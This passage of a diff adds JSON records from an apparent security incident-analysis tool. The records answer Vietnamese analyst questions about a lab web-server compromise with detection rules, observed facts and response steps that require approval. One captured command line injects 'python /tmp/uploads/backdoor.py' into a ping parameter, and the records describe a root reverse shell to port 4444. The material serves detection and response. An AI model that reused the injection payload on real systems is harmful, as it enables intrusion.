+    "F2",
+    "F3",
+    "F4",
+    "F5",
+    "F6",
+    "N1",
+    "N2",
+    "P1",
+    "P10",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "P6",
+    "P7",
+    "P8",
+    "P9",
+    "flow_25daffc7348b",
+    "inc_a4bad2248c44",
+    "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+    "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+    "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+    "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+    "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+    "proc_e0525ee926525ad370ee656be6678ea9968308f9",
+    "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+    "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+    "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+   ],
+   "intent_nodes": [
+    "plain.severity"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Upload file đáng ngờ",
+     "reason": "Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); chỉ xác nhận đã lưu, chưa xác nhận đã thực thi",
+     "rule_id": "suspicious_upload",
+     "contribution": 10.0,
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+     ]
+    },
+    {
+     "label": "Command Injection",
+     "reason": "/ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; kết quả thực thi: timeout",
+     "rule_id": "command_injection",
+     "contribution": 20.0,
+     "evidence_ids": [
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b"
+     ]
+    },
+    {
+     "label": "Web process sinh shell/interpreter bất thường",
+     "reason": "python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh",
+     "rule_id": "web_spawned_shell",
+     "contribution": 25.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8"
+     ]
+    },
+    {
+     "label": "Kết nối ra ngoài từ cây tiến trình (reverse shell/C2)",
+     "reason": "PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode); stdin/stdout gắn vào socket (shell tương tác qua mạng)",
+     "rule_id": "outbound_connection",
+     "contribution": 30.0,
+     "evidence_ids": [
+      "flow_25daffc7348b"
+     ]
+    },
+    {
+     "label": "Thực thi với quyền root (UID 0)",
+     "reason": "PID 19567 (sh) chạy với euid 0 (root)",
+     "rule_id": "privileged_execution",
+     "contribution": 15.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "web_compromise_chain",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 100.0/100, mức critical.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F10",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F11",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 11 — PID 2906 /opt/larp-agent/venv/bin/python -u /opt/larp-agent/vulnerable_web/app.py (UID 0); PID 19567 /bin/sh -c ping -c 1 127.0.0.1;python /tmp/uploads/backdoor.py || python3 /tmp/uploads/bac (UID 0); PID 19568 ping -c 1 127.0.0.1 (UID 0); PID 19569 python /tmp/uploads/backdoor.py (UID 0); PID 19570 /bin/bash (UID 0) (và 6 tiến trình khác).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "P6",
+      "P7",
+      "P8",
+      "P9",
+      "P10"
+     ]
+    },
+    {
+     "fact_id": "F12",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 2 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:24:09 UTC ngày 21/12/2026); TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:24:09 UTC ngày 21/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1",
+      "N2"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "chain_stage:auth_bypass"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Mức Nghiêm trọng — điểm rủi ro 100/100. Vì: kẻ tấn công đã chạy được lệnh trên máy chủ web và có thể điều khiển máy từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập; tiến trình liên quan chạy với quyền cao nhất (root).",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1",
+      "F12",
+      "F11"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "P6",
+      "P7",
+      "P8",
+      "P9",
+      "P10",
+      "N1",
+      "N2"
+     ]
+    },
+    {
+     "text": "Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F10"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "WEB",
+  "incident_id": "inc_a4bad2248c44",
+  "question": "Kẻ tấn công vào bằng đường nào?",
+  "total_s": 1.04,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.entry"
+  ],
+  "conclusion": "Qua ứng dụng web chạy trên máy (tiến trình python, PID 2906), từ địa chỉ 172.16.212.3. Diễn biến đã ghi nhận: (1) Upload file đáng ngờ — Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); (2) Command Injection — /ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; (3) Web process sinh shell/interpreter bất thường — python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh; (4) Kết nối ra ngoài từ cây tiến trình (reverse shell/C2) — PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode).",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.entry"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ]
+   },
+   "question": "Kẻ tấn công vào bằng đường nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Qua ứng dụng web chạy trên máy (tiến trình python, PID 2906), từ địa chỉ 172.16.212.3. Diễn biến đã ghi nhận: (1) Upload file đáng ngờ — Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); (2) Command Injection — /ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; (3) Web process sinh shell/interpreter bất thường — python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh; (4) Kết nối ra ngoài từ cây tiến trình (reverse shell/C2) — PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode).",
+   "model_name": null,
+   "risk_score": {
+    "value": 100.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "critical",
+    "breakdown_source": "web_compromise_chain"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "F4",
+    "F5",
+    "F6",
+    "N1",
+    "N2",
+    "P1",
+    "P10",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "P6",
+    "P7",
+    "P8",
+    "P9",
+    "flow_25daffc7348b",
+    "inc_a4bad2248c44",
+    "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+    "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+    "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+    "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+    "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+    "proc_e0525ee926525ad370ee656be6678ea9968308f9",
+    "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+    "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+    "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+   ],
+   "intent_nodes": [
+    "plain.entry"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Upload file đáng ngờ",
+     "reason": "Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); chỉ xác nhận đã lưu, chưa xác nhận đã thực thi",
+     "rule_id": "suspicious_upload",
+     "contribution": 10.0,
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+     ]
+    },
+    {
+     "label": "Command Injection",
+     "reason": "/ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; kết quả thực thi: timeout",
+     "rule_id": "command_injection",
+     "contribution": 20.0,
+     "evidence_ids": [
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b"
+     ]
+    },
+    {
+     "label": "Web process sinh shell/interpreter bất thường",
+     "reason": "python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh",
+     "rule_id": "web_spawned_shell",
+     "contribution": 25.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8"
+     ]
+    },
+    {
+     "label": "Kết nối ra ngoài từ cây tiến trình (reverse shell/C2)",
+     "reason": "PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode); stdin/stdout gắn vào socket (shell tương tác qua mạng)",
+     "rule_id": "outbound_connection",
+     "contribution": 30.0,
+     "evidence_ids": [
+      "flow_25daffc7348b"
+     ]
+    },
+    {
+     "label": "Thực thi với quyền root (UID 0)",
+     "reason": "PID 19567 (sh) chạy với euid 0 (root)",
+     "rule_id": "privileged_execution",
+     "contribution": 15.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "web_compromise_chain",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 100.0/100, mức critical.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F2",
+     "certainty": "OBSERVED",
+     "statement": "Rule Upload file đáng ngờ đóng góp +10 điểm: Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); chỉ xác nhận đã lưu, chưa xác nhận đã thực thi.",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+     ]
+    },
+    {
+     "fact_id": "F3",
+     "certainty": "OBSERVED",
+     "statement": "Rule Command Injection đóng góp +20 điểm: /ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; kết quả thực thi: timeout.",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b"
+     ]
+    },
+    {
+     "fact_id": "F4",
+     "certainty": "OBSERVED",
+     "statement": "Rule Web process sinh shell/interpreter bất thường đóng góp +25 điểm: python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh.",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Rule Kết nối ra ngoài từ cây tiến trình (reverse shell/C2) đóng góp +30 điểm: PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode); stdin/stdout gắn vào socket (shell tương tác qua mạng).",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "flow_25daffc7348b"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Rule Thực thi với quyền root (UID 0) đóng góp +15 điểm: PID 19567 (sh) chạy với euid 0 (root).",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "chain_stage:auth_bypass"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Qua ứng dụng web chạy trên máy (tiến trình python, PID 2906), từ địa chỉ 172.16.212.3.",
+     "intent": "plain.entry",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ]
+     },
+     "fact_ids": [
+      "F2",
+      "F3",
+      "F4",
+      "F5",
+      "F6"
+     ],
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d",
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "flow_25daffc7348b",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    },
+    {
+     "text": "Diễn biến đã ghi nhận: (1) Upload file đáng ngờ — Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); (2) Command Injection — /ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; (3) Web process sinh shell/interpreter bất thường — python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh; (4) Kết nối ra ngoài từ cây tiến trình (reverse shell/C2) — PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode).",
+     "intent": "plain.entry",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F2",
+      "F3",
+      "F4",
+      "F5",
+      "F6"
+     ],
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d",
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "flow_25daffc7348b",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "WEB",
+  "incident_id": "inc_a4bad2248c44",
+  "question": "Giờ tôi nên làm gì?",
+  "total_s": 1.07,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.next_steps"
+  ],
+  "conclusion": "Nên làm theo thứ tự: 1) Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404. 2) Thu bằng chứng tiến trình python (PID 19569) trước, rồi dừng cây tiến trình bắt đầu từ nó. 3) Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong. 4) Sau khi đã cắt: xoá tệp lạ /tmp/uploads/backdoor.py và sửa chỗ ứng dụng web cho phép tải tệp, chèn lệnh. Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+  "recommendations": [
+   {
+    "text": "Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404.",
+    "requires_approval": true
+   },
+   {
+    "text": "Thu bằng chứng tiến trình python (PID 19569) trước, rồi dừng cây tiến trình bắt đầu từ nó.",
+    "requires_approval": true
+   },
+   {
+    "text": "Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong.",
+    "requires_approval": true
+   },
+   {
+    "text": "Sau khi đã cắt: xoá tệp lạ /tmp/uploads/backdoor.py và sửa chỗ ứng dụng web cho phép tải tệp, chèn lệnh.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.next_steps"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Giờ tôi nên làm gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Nên làm theo thứ tự: 1) Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404. 2) Thu bằng chứng tiến trình python (PID 19569) trước, rồi dừng cây tiến trình bắt đầu từ nó. 3) Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong. 4) Sau khi đã cắt: xoá tệp lạ /tmp/uploads/backdoor.py và sửa chỗ ứng dụng web cho phép tải tệp, chèn lệnh. Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+   "model_name": null,
+   "risk_score": {
+    "value": 100.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "critical",
+    "breakdown_source": "web_compromise_chain"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "F4",
+    "F5",
+    "F6",
+    "N1",
+    "N2",
+    "P1",
+    "P10",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "P6",
+    "P7",
+    "P8",
+    "P9",
+    "flow_25daffc7348b",
+    "inc_a4bad2248c44",
+    "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+    "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+    "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+    "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+    "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+    "proc_e0525ee926525ad370ee656be6678ea9968308f9",
+    "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+    "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+    "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+   ],
+   "intent_nodes": [
+    "plain.next_steps"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Upload file đáng ngờ",
+     "reason": "Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); chỉ xác nhận đã lưu, chưa xác nhận đã thực thi",
+     "rule_id": "suspicious_upload",
+     "contribution": 10.0,
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+     ]
+    },
+    {
+     "label": "Command Injection",
+     "reason": "/ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; kết quả thực thi: timeout",
+     "rule_id": "command_injection",
+     "contribution": 20.0,
+     "evidence_ids": [
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b"
+     ]
+    },
+    {
+     "label": "Web process sinh shell/interpreter bất thường",
+     "reason": "python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh",
+     "rule_id": "web_spawned_shell",
+     "contribution": 25.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8"
+     ]
+    },
+    {
+     "label": "Kết nối ra ngoài từ cây tiến trình (reverse shell/C2)",
+     "reason": "PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode); stdin/stdout gắn vào socket (shell tương tác qua mạng)",
+     "rule_id": "outbound_connection",
+     "contribution": 30.0,
+     "evidence_ids": [
+      "flow_25daffc7348b"
+     ]
+    },
+    {
+     "label": "Thực thi với quyền root (UID 0)",
+     "reason": "PID 19567 (sh) chạy với euid 0 (root)",
+     "rule_id": "privileged_execution",
+     "contribution": 15.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "web_compromise_chain",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 100.0/100, mức critical.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F10",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F11",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 11 — PID 2906 /opt/larp-agent/venv/bin/python -u /opt/larp-agent/vulnerable_web/app.py (UID 0); PID 19567 /bin/sh -c ping -c 1 127.0.0.1;python /tmp/uploads/backdoor.py || python3 /tmp/uploads/bac (UID 0); PID 19568 ping -c 1 127.0.0.1 (UID 0); PID 19569 python /tmp/uploads/backdoor.py (UID 0); PID 19570 /bin/bash (UID 0) (và 6 tiến trình khác).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "P6",
+      "P7",
+      "P8",
+      "P9",
+      "P10"
+     ]
+    },
+    {
+     "fact_id": "F12",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 2 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:24:09 UTC ngày 21/12/2026); TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:24:09 UTC ngày 21/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1",
+      "N2"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404.",
+     "requires_approval": true
+    },
+    {
+     "text": "Thu bằng chứng tiến trình python (PID 19569) trước, rồi dừng cây tiến trình bắt đầu từ nó.",
+     "requires_approval": true
+    },
+    {
+     "text": "Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong.",
+     "requires_approval": true
+    },
+    {
+     "text": "Sau khi đã cắt: xoá tệp lạ /tmp/uploads/backdoor.py và sửa chỗ ứng dụng web cho phép tải tệp, chèn lệnh.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "chain_stage:auth_bypass"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Nên làm theo thứ tự: 1) Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404. 2) Thu bằng chứng tiến trình python (PID 19569) trước, rồi dừng cây tiến trình bắt đầu từ nó. 3) Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong. 4) Sau khi đã cắt: xoá tệp lạ /tmp/uploads/backdoor.py và sửa chỗ ứng dụng web cho phép tải tệp, chèn lệnh.",
+     "steps": [
+      "Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404.",
+      "Thu bằng chứng tiến trình python (PID 19569) trước, rồi dừng cây tiến trình bắt đầu từ nó.",
+      "Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong.",
+      "Sau khi đã cắt: xoá tệp lạ /tmp/uploads/backdoor.py và sửa chỗ ứng dụng web cho phép tải tệp, chèn lệnh."
+     ],
+     "intent": "plain.next_steps",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F11",
+      "F12",
+      "F10"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "P6",
+      "P7",
+      "P8",
+      "P9",
+      "P10",
+      "N1",
+      "N2"
+     ]
+    },
+    {
+     "hint": "where_to_act",
+     "text": "Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+     "intent": "plain.next_steps",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F10"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    }
+   ],
